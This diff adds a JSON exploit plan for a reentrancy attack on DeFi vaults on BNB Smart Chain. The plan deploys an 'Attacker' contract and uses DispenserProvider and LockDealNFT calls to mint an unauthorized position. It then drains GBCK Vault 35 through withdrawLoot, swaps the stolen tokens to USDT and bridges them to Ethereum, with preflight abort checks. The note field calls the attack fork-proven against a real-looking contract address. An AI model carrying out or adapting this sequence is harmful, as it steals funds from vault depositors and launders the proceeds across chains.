@@ -1,0 +1,19 @@
+{
+  "ex_id": "EX-371",
+  "chain_id": 56,
+  "chain": "BSC",
+  "note": "Sequential EOA transactions; forge script builds calldata and EIP-191/EIP-712 signatures from PRIVATE_KEY env. Target is GBCK Vault 35 (0x78b630...) via QAN helper (Vault 49). VON Vault 29 is the dossier target but only ~$0.06 net; GBCK is the fork-proven $14.36 sibling.",
+  "steps": [
+    {"step": 1, "action": "Pancake V2 swapExactETHForTokens BNB->QAN (2*L QAN, ~0.00000973 BNB) and BNB->USDT (0.001 USDT, ~0.00000220 BNB)"},
+    {"step": 2, "action": "Approve Kyber; call fresh SEED_CALLDATA USDT->GBCK (~0.1875 GBCK seed). Do NOT use GBCK/WBNB V2 pair: it is blacklisted in GBCK token contract."},
+    {"step": 3, "action": "Approve VaultManager QAN/GBCK; deploy Attacker; transfer L QAN to Attacker; approve InvestProvider"},
+    {"step": 4, "action": "DispenserProvider.createNewPool([EOA,QAN],[L],sig) => D_T"},
+    {"step": 5, "action": "DispenserProvider.dispenseLock(D_T->InvestProvider build [L,L], sig) => S"},
+    {"step": 6, "action": "DispenserProvider.createNewPool([Attacker,GBCK],[1],sig) => D_U=S+1"},
+    {"step": 7, "action": "Attacker.arm(P,L,validUntil,investSig); LockDealNFT.safeTransferFrom(EOA,LDN,S,abi.encode(1e21,EOA)) triggers reentrant invest and mints P+1 owned by Attacker"},
+    {"step": 8, "action": "Attacker.withdrawLoot(P+1) drains GBCK Vault 35 (6298.370170665638209542 GBCK) to Attacker; Attacker.sweep(GBCK,EOA)"},
+    {"step": 9, "action": "Approve Kyber; call fresh EXIT_CALLDATA GBCK->USDT (14.745952923374939575 USDT fork-proven)"},
+    {"step": 10, "action": "Bridge USDT BSC->Ethereum via LiFi route (quote 14.746 USDT -> 0.009280 ETH ~0.00928 ETH; fallback LiFi Intents USDT->USDC or Binance CEX)"}
+  ],
+  "preflight_abort": ["wrong chain id", "vault 35 inactive", "L==0", "INV/DISP not approved", "QAN/USDT seed route unavailable", "GBCK exit route/build unavailable", "sender BNB below qanIn+usdtBnb+0.0005 BNB", "GBCK vault not drained to 1 wei"]
+}
